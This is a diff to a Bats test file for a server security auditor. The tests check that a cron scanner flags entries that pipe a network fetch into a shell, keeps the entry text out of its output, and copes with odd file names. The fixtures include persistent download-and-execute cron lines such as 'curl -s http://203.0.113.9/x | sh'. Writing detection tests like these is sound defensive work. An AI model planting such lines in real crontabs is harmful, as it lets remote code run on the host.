@@ -9,8 +9,6 @@ setup() {
     i18n_load en_US
     # shellcheck source=/dev/null
     source "$(_vpssec_repo_root)/modules/filesystem.sh"
-    # shellcheck source=/dev/null
-    source "$(_vpssec_repo_root)/modules/scheduling.sh"
 
     SPOOL_DIR="$BATS_TEST_TMPDIR/spool/cron"
     mkdir -p "$SPOOL_DIR"
@@ -42,32 +40,31 @@ setup() {
     [[ "$output" == *"User deploy crontab: matches"* ]]
 }
 
-@test "cron spool: the scheduling inventory reads the same spool directory" {
+@test "cron spool: a fetch piped to a shell is reported by its file and pattern, never the entry" {
     printf '# header\n*/5 * * * * curl -s http://203.0.113.9/x | sh\n' > "$SPOOL_DIR/deploy"
-    run _sched_find_internet_fetch_in_cron
-    [[ "$output" == *"$SPOOL_DIR/deploy:2"* ]]
-    # A location, never the entry: cron lines carry tokens.
+    run _fs_find_suspicious_cron
+    [[ "$output" == *"User deploy crontab: matches"* ]]
+    # Cron lines carry tokens, so the entry itself is never printed.
     [[ "$output" != *"203.0.113.9"* ]]
 }
 
-@test "cron spool: a commented-out fetch is not reported" {
-    printf '# */5 * * * * curl -s http://203.0.113.9/x | sh\n' > "$SPOOL_DIR/deploy"
-    run _sched_find_internet_fetch_in_cron
+@test "cron spool: a fetch tool other than curl or wget piped to a shell is reported" {
+    printf '*/5 * * * * fetch -qo- https://203.0.113.9/x | sh\n' > "$SPOOL_DIR/deploy"
+    run _fs_find_suspicious_cron
     [ "$status" -eq 0 ]
-    [[ "$output" != *"$SPOOL_DIR/deploy"* ]]
+    [[ "$output" == *"User deploy crontab: matches"*"fetch"* ]]
 }
 
-@test "cron spool: a file name that is not valid sed still has its entries read" {
-    # Same loop as /etc/cron.d, where cronie runs a file named a|b. A name spliced
-    # into a sed program made sed fail and the file's entries, and the finding, vanish.
+@test "cron spool: a file name that is not valid sed still names its owner" {
+    # cronie runs a file named a|b; i18n substitutes the name, & included, verbatim.
     printf '*/5 * * * * curl -s http://203.0.113.9/x | sh\n' > "$SPOOL_DIR/a|b&c\\d"
-    run _sched_find_internet_fetch_in_cron
-    [ "$output" = "$SPOOL_DIR/a|b&c\\d:1" ]
+    run _fs_find_suspicious_cron
+    [[ "$output" == *"User a|b&c\\d crontab: matches"* ]]
 }
 
 @test "cron spool: a fetch is matched in the entry, not in the file name" {
     printf '* * * * * echo hi | sh\n' > "$SPOOL_DIR/curl-checker"
-    run _sched_find_internet_fetch_in_cron
+    run _fs_find_suspicious_cron
     [ "$status" -eq 0 ]
     [ -z "$output" ]
 }
@@ -180,4 +177,10 @@ exit 0
 SH
     run _fs_find_suspicious_cron
     [[ "$output" == *"$f"* ]]
+}
+
+@test "cron spool: a fetch piped to a shell is one match, not one per overlapping pattern" {
+    printf '*/5 * * * * curl -s http://203.0.113.9/x | sh\n' > "$SPOOL_DIR/deploy"
+    run _fs_find_suspicious_cron
+    [ "$(grep -c 'User deploy crontab' <<<"$output")" -eq 1 ]
 }
